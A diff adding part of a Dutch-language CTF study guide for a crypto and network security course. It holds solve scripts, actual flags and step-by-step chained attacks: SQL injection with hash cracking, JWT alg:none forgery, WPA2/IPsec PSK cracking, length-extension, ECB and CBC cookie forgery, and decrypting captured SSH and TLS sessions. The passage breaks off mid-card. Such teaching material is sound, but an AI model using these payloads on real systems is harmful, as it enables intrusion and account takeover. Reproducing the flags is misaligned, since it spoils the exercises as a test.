+pk=rdpcap("ssh_capture.pcap")
+cs=sc=b""
+for p in pk:
+    if p.haslayer(TCP) and p.haslayer(Raw):
+        (globals().__setitem__('cs',cs+bytes(p[Raw])) if p[TCP].sport==54321
+         else globals().__setitem__('sc',sc+bytes(p[Raw])))
+        cs=globals()['cs']; sc=globals()['sc']
+# (in de praktijk: parse banners V_C/V_S, KEXINIT I_C/I_S, KEXDH e,f, K_S  -- zie opgave)
+# group14, g=2:
+p=int("FFFFFFFF...FFFFFFFF",16)   # RFC3526 2048-bit MODP (volledige waarde in je slides)
+g=2
+# e,f geparsed uit KEXDH_INIT/REPLY. Server-exponent y is 32-bit:
+N=1&lt;&lt;32; m=isqrt(N)+1
+baby={}; cur=1
+for j in range(m): baby.setdefault(cur,j); cur=cur*g%p
+fac=pow(pow(g,m,p),p-2,p); gamma=f; y=None
+for i in range(m+1):
+    if gamma in baby: y=i*m+baby[gamma]; break
+    gamma=gamma*fac%p
+assert pow(g,y,p)==f
+K=pow(e,y,p)                       # gedeelde geheime sleutel
+# exchange hash H = sha256( str(V_C)|str(V_S)|str(I_C)|str(I_S)|str(K_S)|mpint(e)|mpint(f)|mpint(K) )
+# sessiesleutels: IV_c2s=H(K|H|"A"|H), key_c2s=H(K|H|"C"|H), ...  (sha256, evt. uitbreiden)
+# ontsleutel per richting met aes128-ctr; sla de 32-byte HMAC tussen pakketten over;
+# CHANNEL_DATA (msgtype 94) bevat de output van `cat /flag.txt`.</code></pre></details>
+<p class="tag">Kern: 2048-bit groep maar <b>31-bit</b> privé-exponent ⇒ discrete log triviaal met Baby-step-Giant-step (2^16 stappen).</p></div>
+
+<div class="card"><h3>5 · HTTP"S" (zwak RSA-cert) → <span class="flag">cns{w34k_r54_k3y_1s_n0t_s3cur3_8e4caa}</span></h3>
+<details><summary>Volledig Python-script (Fermat + TLS-PRF + AES-CBC)</summary>
+<pre><code>import struct, hmac, hashlib
+from scapy.all import rdpcap, TCP, Raw
+from Crypto.Cipher import AES
+from math import isqrt
+# 1) cert uit de pcap halen (handshake msg 11) -&gt; openssl x509 -modulus -&gt; n (511-bit)
+n=0x519982AA...4BE3FF9
+# 2) p,q dicht bij elkaar =&gt; Fermat
+a=isqrt(n)+1
+while True:
+    b2=a*a-n; b=isqrt(b2)
+    if b*b==b2: p,q=a-b,a+b; break
+    a+=1
+e=65537; d=pow(e,-1,(p-1)*(q-1))
+# 3) encrypted premaster uit ClientKeyExchange -&gt; decrypt -&gt; strip PKCS1v1.5 -&gt; 48 bytes
+m=pow(int.from_bytes(enc,'big'),d,n); premaster=m.to_bytes(64,'big').split(b"\x00",2)[2][-48:]
+# 4) TLS1.0 PRF (MD5 XOR SHA1 over halve secret)
+def Ph(sec,seed,n,hf):
+    out=b"";A=seed
+    while len(out)&lt;n: A=hmac.new(sec,A,hf).digest(); out+=hmac.new(sec,A+seed,hf).digest()
+    return out[:n]
+def PRF(sec,label,seed,n):
+    L=len(sec); a=Ph(sec[:(L+1)//2],label+seed,n,hashlib.md5); b=Ph(sec[L//2:],label+seed,n,hashlib.sha1)
+    return bytes(x^y for x,y in zip(a,b))
+master=PRF(premaster,b"master secret",client_random+server_random,48)
+kb=PRF(master,b"key expansion",server_random+client_random,104)
+# volgorde: cMAC(20) sMAC(20) cKey(16) sKey(16) cIV(16) sIV(16)
+swk,siv=kb[56:72],kb[88:104]
+# 5) AES-128-CBC decrypt van de server-app-data (IV ketent per record), strip MAC+padding
+# =&gt; de HTTP-response bevat de flag</code></pre></details>
+<p class="tag">Kern: 511-bit modulus met p≈q ⇒ Fermat kraakt het in milliseconden; daarna is het gewoon RSA-decrypt + standaard TLS-sleutelafleiding.</p></div>
+
+<div class="card"><h3>Bonus · Better Hash (topic 3) → <span class="flag">cns{7f91c6f8c3d14af8b9f52d6b7f6e13c4}</span></h3>
+<p>Volledig omkeerbare "hash" — zie topic 3, variatie 1 voor het inverse-script.</p></div>
+</section>
+<!-- ===== MEERSTAPS ===== -->
+<section class="topic" id="tmulti" data-title="Meerstaps & combinaties">
+<h2>Meerstaps / gecombineerde opgaves — elke keten volledig uitgelegd</h2>
+<p class="tag">Veel opgaves bestaan uit lagen: je lost iets op, dat onthult een wachtwoord/sleutel/URL/hint, en daarmee open je de volgende laag. Elke laag die je oplost levert punten op. Hieronder leg ik eerst uit <b>hoe je herkent dat je nog niet bij de flag bent</b>, en daarna werk ik een reeks concrete combinaties helemaal uit — wat je ziet, waarom je elke stap doet, de commando's, hoe de output eruitziet, en hoe die de volgende stap voedt.</p>
+
+<div class="card"><h3>Hoe je herkent dat je in een tussenstap zit (en niet bij de flag)</h3>
+<p>De flag ziet er altijd uit als <code>cns{...}</code>. Krijg je iets anders, dan is dat bijna altijd materiaal voor de volgende stap. Gebruik deze lijst:</p>
+<ul>
+<li><b>Leesbare tekst, maar geen <code>cns{...}</code></b> → het is waarschijnlijk een <i>wachtwoord</i>, een <i>sleutel</i>, een <i>URL</i> of een <i>instructie</i> ("knock on port 9001 first"). Gebruik het ergens.</li>
+<li><b>Een heel groot getal</b> (tientallen cijfers) → dit is bijna zeker een <code>m</code> die je nog naar bytes moet omzetten: <code>long_to_bytes(m)</code>. Pas daarna zie je tekst.</li>
+<li><b>Een reeks die alleen uit <code>0-9a-f</code> bestaat</b> → hex. Doe <code>bytes.fromhex(...)</code> en kijk opnieuw.</li>
+<li><b>Een reeks die eindigt op <code>=</code> of <code>==</code></b> → base64. Doe <code>base64.b64decode(...)</code> en kijk opnieuw.</li>
+<li><b>16 of 32 bytes die nergens op lijken</b> → dit is vermoedelijk een <i>AES-sleutel</i> of <i>IV</i> (ruwe bytes), geen tekst. Bewaar het om een ander bestand te ontsleutelen.</li>
+<li><b>Bytes die niet decoderen als tekst én niet als hex/base64</b> → mogelijk nóg een encryptielaag (XOR, een tweede cipher), of een bestand (check de eerste bytes: <code>PK</code>=zip, <code>\x89PNG</code>=png).</li>
+</ul>
+<p>Reflex: pel steeds één laag en kijk opnieuw. Dit hulpfunctietje probeert de gangbare lagen in één keer:</p>
+<pre><code>import base64, codecs
+def peel(s):
+    """Geef een string/bytes; print welke decodering leesbare output geeft."""
+    if isinstance(s, bytes):
+        try: s = s.decode()
+        except: pass
+    for naam, fn in [
+        ("base64", lambda x: base64.b64decode(x + "="*(-len(x)%4))),
+        ("hex",    lambda x: bytes.fromhex(x)),
+        ("base64url", lambda x: base64.urlsafe_b64decode(x + "="*(-len(x)%4))),
+        ("rot13",  lambda x: codecs.decode(x, "rot13").encode()),
+        ("reverse",lambda x: x[::-1].encode()),
+    ]:
+        try:
+            uit = fn(s)
+            leesbaar = all(9 &lt;= b &lt; 127 for b in uit)
+            print(f"{naam:9} -&gt; {uit!r}   {'(leesbaar)' if leesbaar else ''}")
+        except Exception:
+            pass
+peel("NzM2ZTczN2I2ZTY1NzM3NDY1NjQ3ZA==")</code></pre></div>
+
+<div class="card"><h3>Combinatie — Geneste encodinglagen (base64 → hex → XOR)</h3>
+<p><b>Wat je ziet:</b> een lange reeks letters/cijfers die eindigt op <code>==</code>, zonder duidelijke betekenis.</p>
+<ol class="steps">
+<li><b>Herken de buitenste laag.</b> Eindigt op <code>==</code> → base64. <code>stap1 = base64.b64decode(blob)</code>. De output is bijvoorbeeld <code>b'736e737b...7d'</code>.</li>
+<li><b>Kijk opnieuw.</b> <code>stap1</code> bevat alleen tekens <code>0-9a-f</code> → dat is hex. <code>stap2 = bytes.fromhex(stap1.decode())</code>. De output is nu bijvoorbeeld onleesbare bytes.</li>
+<li><b>Nog een laag?</b> Als <code>stap2</code> niet leesbaar is, probeer single-byte XOR: loop alle 256 sleutels, zoek <code>cns{</code>. Als je <code>cns{</code> ziet, heb je de flag én de XOR-sleutel.</li>
+</ol>
+<pre><code>blob = "..."                 # de base64-string uit de opgave
+s1 = base64.b64decode(blob)
+s2 = bytes.fromhex(s1.decode())
+for k in range(256):
+    uit = bytes(b ^ k for b in s2)
+    if b"cns{" in uit:
+        print("XOR-sleutel", k, "-&gt;", uit); break
+</code></pre>
+<p><b>Waarom dit werkt:</b> CTF-makers stapelen encodings om je te laten oefenen in herkennen. Elke laag is triviaal te pellen; de kunst is te blijven kijken tot je de flag ziet.</p></div>
+
+<div class="card"><h3>Combinatie — WPA2-wachtwoord kraken → versleuteld HTTP-verkeer lezen <span class="pill solved">Handshake</span></h3>
+<p><b>Wat je ziet:</b> een pcap met een Wi-Fi-handshake en een woordenlijst, en de opdracht zegt dat de flag in een "protected HTTP response" zit.</p>
+<ol class="steps">
+<li><b>Haal de handshake-waarden uit de pcap.</b> Je hebt de SSID (uit de beacon), de twee nonces (ANonce uit M1, SNonce uit M2) en de MIC uit M2 nodig. Zie topic 8 voor welk byte-offset wat is.</li>
+<li><b>Kraak het wachtwoord.</b> Voor elke kandidaat uit de woordenlijst bereken je PMK → PTK → KCK, en je controleert of de MIC die jij over M2 berekent gelijk is aan de MIC in de pcap. Matcht hij, dan is dat het wachtwoord. <b>Output:</b> <code>handshake2026</code>. <i>Waarom:</i> het handshake stuurt het wachtwoord nooit mee, maar de MIC bewijst dat beide kanten het kennen — dus de MIC is je test-orakel.</li>
+<li><b>Leid de dataleutel (TK) af</b> uit de PTK van het juiste wachtwoord.</li>
+<li><b>Ontsleutel de dataframes</b> met AES-CCMP en de TK, plak de HTTP-response weer samen. <b>Output:</b> <code>HTTP/1.1 200 OK ... FLAG=cns{0ffl1n3_h4ndsh4k3_cr4ck3d}</code>.</li>
+</ol>
+<p><b>De keten:</b> de flag zat niet in het handshake, maar in verkeer dat je pas kón lezen nadat je het wachtwoord had. Volledig script in de Walkthroughs-tab.</p></div>
+
+<div class="card"><h3>Combinatie — Web of Trust: vertrouwensketen → juiste geheime sleutel → bericht ontsleutelen <span class="pill solved">Web of Trust</span></h3>
+<p><b>Wat je ziet:</b> een map met één root-sleutel, een stapel publieke sleutels met nietszeggende namen, een stapel geheime sleutels ("vaults"), en één versleuteld bericht.</p>
+<ol class="steps">
+<li><b>Importeer alle sleutels</b> in een schone keyring en bekijk wie wie getekend heeft met <code>gpg --check-sigs --with-colons</code>. <i>Waarom:</i> vertrouwen loopt alleen via handtekeningen vanaf de root — de namen zijn nep.</li>
+<li><b>Volg de keten vanaf de root.</b> Je leest telkens: welke sleutel is getekend door een al-vertrouwde sleutel? Zo krijg je Root → Level 1 → Level 2 → Level 3 Reviewer. De andere sleutels blijken een losse groep die de root nooit bereikt (afleiders).</li>
+<li><b>Koppel de eind-sleutel aan de juiste vault.</b> Kijk naar welke keyid het bericht versleuteld is (<code>gpg --list-packets message.asc</code>), en zoek welke vault diezelfde keyid heeft. <b>Output:</b> <code>vault-03.asc</code>. <i>Dit is de "sleutel-past-op-slot"-stap.</i></li>
+<li><b>Importeer die geheime sleutel en ontsleutel.</b> <b>Output:</b> <code>cns{w0t_1s_4_ch41n_n0t_4_w3b}</code>.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — n factoriseren → RSA ontsleutelen → getal naar tekst</h3>
+<p><b>Wat je ziet:</b> een <code>challenge.json</code> met <code>n</code>, <code>e</code>, <code>c</code>, en geen plaintext.</p>
+<ol class="steps">
+<li><b>Bepaal de RSA-zwakte.</b> Kijk naar e (klein? enorm?) en n (klein? p≈q? gedeeld met een andere n?). Hier: n is factoriseerbaar. <i>Waarom eerst dit:</i> de aanval hangt volledig af van welke zwakte er is (zie topic 5).</li>
+<li><b>Factoriseer n</b> met de passende methode (bijv. Fermat als p≈q) → je krijgt p en q.</li>
+<li><b>Bereken de privésleutel en ontsleutel.</b> <code>d = inv(e,(p-1)*(q-1)); m = pow(c,d,n)</code>. <b>Output:</b> een groot getal zoals <code>3133...</code>.</li>
+<li><b>Zet het getal om naar bytes.</b> <code>long_to_bytes(m)</code>. <i>Waarom:</i> de plaintext was <code>m = bytes_to_long(FLAG)</code>, dus je moet terug. <b>Output:</b> <code>b'cns{...}'</code> — of nog een base64-laag die je pelt.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — SQL-injectie → wachtwoordhash → kraken → inloggen → flag</h3>
+<p><b>Wat je ziet:</b> een zoek-API of login waar je input de database raakt; de flag staat niet in de zichtbare producten.</p>
+<ol class="steps">
+<li><b>Bevestig de injectie</b> met <code>q='</code> (fout?) en <code>q=' OR '1'='1</code> (alles terug?).</li>
+<li><b>Dump de gebruikerstabel</b> via UNION SELECT (zie topic 9). <b>Output:</b> een rij zoals <code>admin : 5f4dcc3b5aa765d61d8327deb882cf99</code>.</li>
+<li><b>Herken de hash op lengte.</b> 32 hex-tekens → MD5. <i>Waarom:</i> dat bepaalt de hashcat-mode.</li>
+<li><b>Kraak de hash</b> tegen rockyou: <code>hashcat -m 0 hash.txt rockyou.txt</code>. <b>Output:</b> <code>admin:password</code>.</li>
+<li><b>Log in met die credentials.</b> De admin-pagina toont de flag (of een volgende hint).</li>
+</ol>
+<p><i>Waarom een keten:</i> de SQLi geeft je geen flag maar een hash; de hash geeft je een wachtwoord; het wachtwoord geeft je toegang.</p></div>
+
+<div class="card"><h3>Combinatie — JWT ontleden → als admin vervalsen → admin-endpoint → flag</h3>
+<p><b>Wat je ziet:</b> na inloggen krijg je een token met drie delen gescheiden door punten.</p>
+<ol class="steps">
+<li><b>Decodeer de drie delen</b> (base64url). <b>Output:</b> header <code>{"alg":"HS256"}</code>, payload <code>{"user":"guest","role":"user"}</code>. <i>Waarom:</i> je moet zien wat je mag veranderen en hoe het getekend is.</li>
+<li><b>Kies de aanval.</b> Probeer eerst <code>alg:none</code>: zet de header op <code>{"alg":"none","typ":"JWT"}</code>, de payload op <code>"role":"admin"</code>, en laat het handtekening-deel leeg (token eindigt op een punt).</li>
+<li><b>Stuur het vervalste token</b> naar de beschermde pagina: <code>Authorization: Bearer &lt;token&gt;</code>. <b>Output:</b> de /admin-pagina met de flag.</li>
+<li><b>Als <code>alg:none</code> niet werkt:</b> probeer de andere JWT-aanvallen uit topic 4 (ontbrekende verificatie, RS256→HS256-verwarring, zwak secret).</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — DSA-fout → privésleutel → afgeleide AES-sleutel → flag <span class="pill solved">Double Entry</span></h3>
+<p><b>Wat je ziet:</b> twee gesigneerde berichten (DSA) plus een versleutelde flag; de sleutel is "afgeleid van de privésleutel".</p>
+<ol class="steps">
+<li><b>Controleer of de twee handtekeningen dezelfde r hebben.</b> Zo ja, is dezelfde nonce k hergebruikt. <i>Waarom:</i> dat is precies de fout die de privésleutel lekt.</li>
+<li><b>Bereken k, dan de privésleutel x</b> met de formules uit topic 6. Controleer met <code>pow(g,x,p)==y</code>. <b>Output:</b> het getal x.</li>
+<li><b>Leid de symmetrische sleutel af</b> zoals de opgave beschrijft (bijv. <code>sha256(str(x))</code>).</li>
+<li><b>Ontsleutel/XOR de flag-ciphertext</b> met die sleutel. <b>Output:</b> <code>cns{...}</code>.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — Zwak TLS-cert → sessie ontsleutelen → token → vervolgverzoek <span class="pill solved">HTTP"S"</span></h3>
+<p><b>Wat je ziet:</b> een pcap met een HTTPS-sessie; het servercertificaat heeft een verdacht korte sleutel.</p>
+<ol class="steps">
+<li><b>Haal het certificaat uit de pcap</b> en lees de moduluslengte (<code>openssl x509 -modulus</code>). 511 bit → factoriseerbaar.</li>
+<li><b>Factoriseer n</b> (hier Fermat want p≈q) → privésleutel.</li>
+<li><b>Ontsleutel de "premaster secret"</b> uit het ClientKeyExchange-bericht, leid de sessiesleutels af (TLS-PRF), en ontsleutel de application data. <b>Output:</b> de HTTP-response. Hier stond de flag direct; in een variant staat er een token of URL.</li>
+<li><b>Gebruik dat token/URL</b> voor het volgende verzoek, als de opgave daarom vraagt.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — Padding oracle → plaintext is een sleutel → bestand ontsleutelen</h3>
+<p><b>Wat je ziet:</b> een server die CBC gebruikt en verschillend reageert op geldige vs ongeldige padding, plus ergens een los versleuteld bestand.</p>
+<ol class="steps">
+<li><b>Voer de padding-oracle-aanval uit</b> (topic 2) om de plaintext van de cookie/blob byte per byte te herstellen, zonder de sleutel. <b>Output:</b> bijvoorbeeld <code>key=4f3c...</code> (32 hex-tekens).</li>
+<li><b>Herken dat dit een sleutel is, geen flag</b> (geen <code>cns{</code>, wel 16/32 bytes). <i>Dit is de tussenstap.</i></li>
+<li><b>Gebruik die sleutel</b> om het losse bestand (AES) te ontsleutelen. <b>Output:</b> de flag.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — Two-time pad geeft maar een HALVE flag → rest raden (crib dragging)</h3>
+<p><b>Wat je ziet:</b> twee berichten met dezelfde keystream, maar de bekende plaintext is korter dan het geheim.</p>
+<ol class="steps">
+<li><b>Bereken de keystream</b> uit het bekende paar en ontsleutel het geheim — maar alleen zo ver als de keystream reikt. <b>Output:</b> bijvoorbeeld <code>cns{the_fl</code> en daarna rommel.</li>
+<li><b>Gebruik dat je de rest nog niet kent</b> als teken dat je moet "crib draggen": XOR de twee ciphertexts met elkaar (dan valt de keystream weg) en schuif gegokte woorden/underscores door tot beide berichten leesbaar blijven.</li>
+<li><b>Vul de flag aan</b> tot je de sluit-<code>}</code> hebt. <i>Waarom:</i> de keystream was te kort, dus het laatste stuk flag moet je uit de structuur afleiden.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — Port knocking → /flag geeft een versleutelde blob → pellen</h3>
+<p><b>Wat je ziet:</b> <code>/flag</code> geeft 403 "DROP"; er is een knockd-config.</p>
+<ol class="steps">
+<li><b>Lees de knock-volgorde en timing</b> uit de config en klop de poorten in volgorde binnen de tijdslimiet (topic 9).</li>
+<li><b>Vraag onmiddellijk /flag.</b> <b>Output:</b> soms direct de flag, soms een base64/hex-blob.</li>
+<li><b>Is het een blob?</b> Pel de encodinglagen (eerste combinatie hierboven) tot je <code>cns{</code> ziet.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — Hash-chain voorspellen → volgende fase ontgrendelen <span class="pill net">Space Race</span></h3>
+<p><b>Wat je ziet:</b> een server die je telkens de "volgende code" vraagt, waarbij elke code uit de vorige volgt.</p>
+<ol class="steps">
+<li><b>Bepaal de keten-regel.</b> Meestal <code>volgende = sha256(ruwe_bytes(vorige))</code>. <i>Valkuil:</i> hash de <b>ruwe bytes</b> (<code>bytes.fromhex(code)</code>), niet de hex-tekst — anders klopt niets.</li>
+<li><b>Voorspel en stuur</b> genoeg codes om de volgende fase te bereiken. <b>Output:</b> de fase geeft de flag of een nieuwe uitdaging.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — Open sleuteldirectory → geheim is een wachtwoord → ander endpoint <span class="pill net">Phone Book</span></h3>
+<p><b>Wat je ziet:</b> een publieke ElGamal-directory waar de afzender naar een opgevraagde naam versleutelt.</p>
+<ol class="steps">
+<li><b>Registreer je eigen sleutel</b> (waarvan jij de privésleutel kent) en laat de afzender naar jou versleutelen (topic 7).</li>
+<li><b>Ontsleutel het geheim.</b> <b>Output:</b> bijvoorbeeld een wachtwoord of token, geen flag.</li>
+<li><b>Gebruik dat op een login/endpoint</b> dat de opgave noemt. <b>Output:</b> de flag.</li>
+</ol></div>
+
+<div class="card"><h3>Combinatie — pcap → bestand eruit halen → stego/encoding → flag</h3>
+<p><b>Wat je ziet:</b> een pcap waarin een bestand (afbeelding/zip) over HTTP is verstuurd.</p>
+<ol class="steps">
+<li><b>Exporteer het bestand</b> uit de capture: Wireshark → <b>File → Export Objects → HTTP</b>, of <code>tshark -r cap.pcapng --export-objects http,/tmp/out/</code>.</li>
+<li><b>Onderzoek het bestand.</b> <code>strings bestand | grep cns</code>, <code>binwalk bestand</code> (verborgen archief?), EXIF-data, of een encodinglaag. <i>Waarom:</i> de flag zit vaak niet in de pakketten zelf maar in het verstuurde bestand.</li>
+<li><b>Haal de flag eruit.</b></li>
+</ol>
+<pre><code>tshark -r cap.pcapng --export-objects http,/tmp/out/
+strings /tmp/out/* | grep -i cns
+binwalk -e /tmp/out/*          # pakt verborgen archieven uit</code></pre></div>
+
+<div class="card"><h3>Combinatie — Zwakke IPsec-PSK → IKE kraken → ESP-verkeer ontsleutelen → binnenpakket</h3>
+<p><b>Wat je ziet:</b> een pcap met een IKE/ISAKMP-handshake (UDP 500) gevolgd door ESP-pakketten (protocol 50) die je niet kunt lezen, plus de hint dat er een zwak "pre-shared key" is.</p>
+<ol class="steps">
+<li><b>Herken de fases.</b> In Wireshark zie je eerst ISAKMP-pakketten (de IKE-onderhandeling), daarna ESP met oplopende sequence numbers. <i>Waarom dit een keten is:</i> ESP is versleuteld met sleutels die uit de PSK + de IKE-nonces worden afgeleid — zonder de PSK kun je ESP niet lezen.</li>
+<li><b>Haal de IKE-parameters eruit.</b> Noteer de twee nonces (Ni, Nr), de DH-publieke waarden, de cookies (SPI's) en de gekozen cipher/hash uit de SA-payload. In IKEv1 aggressive mode zit er ook een hash die van de PSK afhangt — dat is je kraak-orakel.</li>
+<li><b>Kraak de PSK offline.</b> Voor elke kandidaat uit je woordenlijst leid je SKEYID af (<code>prf(PSK, Ni|Nr)</code> in main/aggressive mode) en herbereken je de hash die in de capture staat. Matcht hij, dan is dat de PSK. <code>ikecrack</code> of een klein eigen scriptje doet dit. <b>Output:</b> bijv. <code>vpnsecret2026</code>.</li>
+<li><b>Leid de ESP-sleutels af.</b> Uit SKEYID → SKEYID_d → KEYMAT per SPI krijg je de encryptie- en auth-sleutel voor ESP (zie topic 9, IPsec SA/KEYMAT).</li>
+<li><b>Ontsleutel ESP in Wireshark.</b> Edit → Preferences → Protocols → ESP → vink "Attempt to detect/decode encrypted ESP payloads" en vul per SPI de sleutel + algoritme in. <b>Output:</b> de binnen-IP-pakketten verschijnen; daarin een HTTP- of ICMP-payload met <code>cns{...}</code>.</li>
+</ol>
+<p><b>De keten:</b> PSK (uit woordenlijst) → IKE-sleutels → ESP-sleutels → binnenpakket → flag. Elke pijl is een aparte stap die je afzonderlijk kunt controleren.</p></div>
+
+<div class="card"><h3>Combinatie — Length-extension → ondertekend API-verzoek vervalsen → admin → flag</h3>
+<p><b>Wat je ziet:</b> een API waar verzoeken worden "getekend" met <code>sig = MD5(secret || message)</code> (of SHA1/SHA256), en je kent een geldig <code>message</code> + <code>sig</code>, maar niet het secret. Je mag <code>admin=true</code> niet gewoon toevoegen omdat de sig dan niet klopt.</p>
+<ol class="steps">
+<li><b>Herken de kwetsbaarheid.</b> De handtekening is een <i>kale hash van secret-ervoor-geplakt</i>, geen HMAC. Dat is precies length-extension-kwetsbaar (zie topic 3). <i>Waarom een keten:</i> je gebruikt de hash-zwakte om een web-autorisatie te breken.</li>
+<li><b>Gok de secret-lengte</b> (vaak 8–32). Voor elke gok bereken je de padding die MD5 intern aan <code>secret||message</code> toevoegt.</li>
+<li><b>Verleng de hash.</b> Met <code>hlextend</code> geef je de bekende <code>sig</code> als startstaat en hang je <code>&amp;admin=true</code> aan. Je krijgt een nieuwe geldige <code>sig'</code> + het nieuwe bericht <code>message || padding || &amp;admin=true</code> — zonder het secret te kennen.</li>
+<li><b>Stuur het vervalste verzoek.</b> Werkt het niet, probeer de volgende lengte-gok. <b>Output:</b> admin-respons met de flag.</li>
+</ol>
+<pre><code>import hlextend
+h = hlextend.new('md5')
+# bekende data en de appended data; secretlen is je gok
+nieuw = h.extend(b'&amp;admin=true', b'user=guest', secret_length, known_sig)
+print(nieuw)            # het nieuwe bericht (met rare padding-bytes)
+print(h.hexdigest())    # de nieuwe geldige handtekening</code></pre>
+<p><b>De keten:</b> bekende sig → length-extension → geldige admin-sig → admin-endpoint → flag.</p></div>
+
+<div class="card"><h3>Combinatie — Common-modulus RSA → één m terugrekenen → encoding pellen</h3>
+<p><b>Wat je ziet:</b> hetzelfde bericht is naar dezelfde <code>n</code> versleuteld met twee verschillende exponenten <code>e1</code>, <code>e2</code> → je hebt <code>n, e1, c1, e2, c2</code>.</p>
+<ol class="steps">
+<li><b>Herken common modulus.</b> Zelfde n, verschillende e, zelfde plaintext. Voorwaarde: <code>gcd(e1,e2)==1</code>. <i>Waarom dit werkt:</i> dan bestaan er a,b met <code>a·e1 + b·e2 = 1</code>, en <code>c1^a · c2^b ≡ m (mod n)</code> — zonder n te factoriseren.</li>
+<li><b>Bereken a,b</b> met het uitgebreide Euclidische algoritme. Eén van beide is negatief → gebruik de modulaire inverse van die ciphertext.</li>
+<li><b>Combineer.</b> <code>m = (pow(c1,a,n) * pow(inv(c2,n), -b, n)) % n</code> (met tekens netjes afgehandeld). <b>Output:</b> een groot getal.</li>
+<li><b>Pel verder.</b> <code>long_to_bytes(m)</code> → vaak direct <code>cns{...}</code>, soms nog een base64-laag. Kijk opnieuw.</li>
+</ol>
+<pre><code>from Crypto.Util.number import long_to_bytes, inverse
+def egcd(a,b):
+    if b==0: return (a,1,0)
+    g,x,y=egcd(b,a%b); return (g,y,x-(a//b)*y)
+g,a,b = egcd(e1,e2)                 # g moet 1 zijn
+if a&lt;0: c1=inverse(c1,n); a=-a
+if b&lt;0: c2=inverse(c2,n); b=-b
+m = (pow(c1,a,n)*pow(c2,b,n))%n
+print(long_to_bytes(m))</code></pre>
+<p><b>De keten:</b> twee ciphertexts → gecombineerd tot m → bytes → eventueel nog een laag → flag.</p></div>
+
+<div class="card"><h3>Combinatie — DH met zwakke parameters → discrete log (BSGS) → sessiesleutel → chat ontsleutelen</h3>
+<p><b>Wat je ziet:</b> een pcap of bestand met een Diffie-Hellman-uitwisseling (kleine of gladde <code>p</code>), de publieke waarden <code>A</code>, <code>B</code>, en daarna AES-versleuteld "chat"-verkeer.</p>
+<ol class="steps">
+<li><b>Lees p, g, A, B.</b> Is p klein (zeg &lt; 2^50) of is p-1 glad (alleen kleine priemfactoren)? Dan is de discrete log haalbaar. <i>Waarom een keten:</i> uit de discrete log krijg je de geheime exponent, daaruit de gedeelde sleutel, daarmee lees je de chat.</li>
+<li><b>Bereken de geheime exponent.</b> Klein p → Baby-step Giant-step (<code>a = dlog(g, A, p)</code>). Glad p-1 → Pohlig-Hellman. <b>Output:</b> bijv. <code>a = 1337</code>.</li>
+<li><b>Bereken de gedeelde sleutel.</b> <code>s = pow(B, a, p)</code>. Leid de AES-sleutel af zoals de opgave zegt (vaak <code>sha256(long_to_bytes(s))[:16]</code>).</li>
+<li><b>Ontsleutel de chat.</b> <b>Output:</b> het gesprek met <code>cns{...}</code>.</li>
+</ol>
+<pre><code>def bsgs(g,h,p):
+    import math; m=math.isqrt(p)+1
+    tbl={pow(g,j,p):j for j in range(m)}
+    f=pow(g,(p-2)*m,p)                 # g^(-m) mod p (p priem)
+    y=h
+    for i in range(m):
+        if y in tbl: return i*m+tbl[y]
+        y=(y*f)%p
+    return None
+a = bsgs(g,A,p); s = pow(B,a,p)</code></pre>
+<p><b>De keten:</b> publieke DH-waarden → discrete log → gedeeld geheim → AES-sleutel → chat → flag.</p></div>
+
+<div class="card"><h3>Combinatie — PRNG (LCG) herstellen → keystream voorspellen → tweede bericht ontsleutelen</h3>
+<p><b>Wat je ziet:</b> twee berichten die met een stream uit een zelfgemaakte generator zijn versleuteld; van het eerste ken je (een stuk) plaintext, het tweede is de flag.</p>
+<ol class="steps">
+<li><b>Herstel de keystream van bericht 1.</b> <code>keystream = ciphertext1 XOR plaintext1</code>. Dat zijn de eerste outputs van de generator.</li>
+<li><b>Herken de generator.</b> Is het een LCG (<code>x = (a·x + c) mod m</code>)? Met een paar opeenvolgende outputs kun je a en c oplossen (zie topic 1). Is het Python's <code>random</code>? Gebruik <code>randcrack</code> (624 x 32-bit outputs). <i>Waarom een keten:</i> je gebruikt de voorspelbaarheid van de PRNG om vóórúit te rekenen.</li>
+<li><b>Voorspel de volgende keystream-bytes</b> (voorbij bericht 1) en genereer de keystream voor bericht 2.</li>
+<li><b>Ontsleutel bericht 2.</b> <code>flag = ciphertext2 XOR keystream2</code>. <b>Output:</b> <code>cns{...}</code>.</li>
+</ol>
+<p><b>De keten:</b> bekend klaartekstpaar → keystream → PRNG-staat → voorspelde keystream → tweede bericht → flag. De fout: een PRNG hergebruiken/als cipher gebruiken is geen echte sleutel.</p></div>
+
+<div class="card"><h3>Combinatie — ECB cut-and-paste → admin-cookie in elkaar knippen → flag</h3>
+<p><b>Wat je ziet:</b> een site die je een cookie geeft van de vorm <code>user=&lt;naam&gt;&amp;role=user</code>, versleuteld met AES-ECB, en je mag je eigen naam kiezen.</p>
+<ol class="steps">
+<li><b>Herken ECB.</b> Gelijke plaintext-blokken geven gelijke ciphertext-blokken (zie topic 2). Dat betekent dat je ciphertext-blokken kunt <i>verplaatsen/plakken</i> zonder de sleutel.</li>
+<li><b>Lijn de blokken uit.</b> Blokken zijn 16 bytes. Kies een naam zodat <code>role=</code> precies op een blokgrens eindigt, en zodat je ergens ook een blok krijgt dat exact <code>admin&lt;padding&gt;</code> bevat.</li>
+<li><b>Vraag twee cookies op</b> met zorgvuldig gekozen namen: één levert je het "admin"-blok, de ander de rest.</li>
+<li><b>Knip en plak de ciphertext-blokken</b> zodat het ontsleutelde resultaat <code>...&amp;role=admin</code> wordt, en stuur dat als cookie. <b>Output:</b> admin-toegang → flag.</li>
+</ol>
+<p><b>De keten:</b> gekozen plaintext → blok-uitlijning → ciphertext-blokken herschikken → vervalste admin-cookie → flag. Je breekt autorisatie zonder ooit de sleutel te kennen.</p></div>
+
+<div class="card"><h3>Combinatie — CBC bit-flipping → <code>role=user</code> naar <code>role=admin</code> → flag</h3>
+<p><b>Wat je ziet:</b> een AES-CBC-cookie; als je een byte in de ciphertext verandert, verandert voorspelbaar één byte in het <i>volgende</i> blok (en verminkt het huidige).</p>
+<ol class="steps">
